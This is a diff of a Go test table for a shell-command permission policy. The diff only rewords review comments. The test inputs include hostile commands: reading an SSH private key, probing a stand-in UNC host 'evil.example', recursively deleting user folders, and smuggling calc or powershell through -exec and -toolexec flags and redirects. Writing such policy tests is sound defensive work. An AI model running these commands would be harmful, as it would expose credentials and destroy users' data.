@@ -69,7 +69,7 @@ func TestCommand(t *testing.T) {
 		{"Get-Content main.go | Select-Object -First 20", policy.Ask},
 		{"git grep -o foo", policy.Ask},
 		{"cat main.go", policy.Ask},
-		// second review, 3 Dec
+		// second review
 		{`Get-Content FileSystem::C:\Users\me\.ssh\id_rsa`, policy.Ask},
 		{`Test-Path FileSystem::\\evil.example\share\x`, policy.Ask},
 		{`cd FileSystem::C:\Users\me; go test -coverprofile=c.out`, policy.Ask},
@@ -111,7 +111,7 @@ func TestCommand(t *testing.T) {
 		{"Remove-Item -Recurse -Force .\\dist", policy.Ask},
 		{"npm install", policy.Ask},
 		{"& $tool --x", policy.Ask},
-		// review 3 Dec: each of these was allowed by the first policy
+		// first review: each of these was allowed by the first policy
 		{"ForEach-Object -InputObject 1 -Process { Start-Process calc }", policy.Ask},
 		{`Get-Item C:\Windows\x.txt | ForEach-Object Delete`, policy.Ask},
 		{`Get-ChildItem | Where-Object { Remove-Item -Recurse C:\Users }`, policy.Ask},
@@ -170,7 +170,7 @@ func TestCommand(t *testing.T) {
 		{"winget install foo", policy.Deny},
 		{"reg add HKCU\\Software\\x", policy.Deny},
 		{"gh pr create", policy.Deny},
-		// review 13 Dec
+		// third review
 		{`rm .\build; rm -r C:\Users\me\Documents`, policy.Deny},
 		{`Remove-Item .\x; Remove-Item -Recurse ..\..\other`, policy.Deny},
 		{`Remove-Item -Path:C:\Users\me\Documents -Recurse`, policy.Deny},
@@ -186,7 +186,7 @@ func TestCommand(t *testing.T) {
 		{`cd sub; go build -o ..\out.exe`, policy.Allow},
 		{`cd D:\proj\shared; go build -o ..\..\Windows\x.exe`, policy.Ask},
 		{"pushd sub; go test; popd; go vet", policy.Allow},
-		// Gemini review 13 Dec: redirects need no space before them
+		// Gemini review: redirects need no space before them
 		{"go>$null test -exec=calc", policy.Deny},
 		{"go>$null build -toolexec=powershell .", policy.Deny},
 		{"go 2>&1 test -exec=calc", policy.Deny},
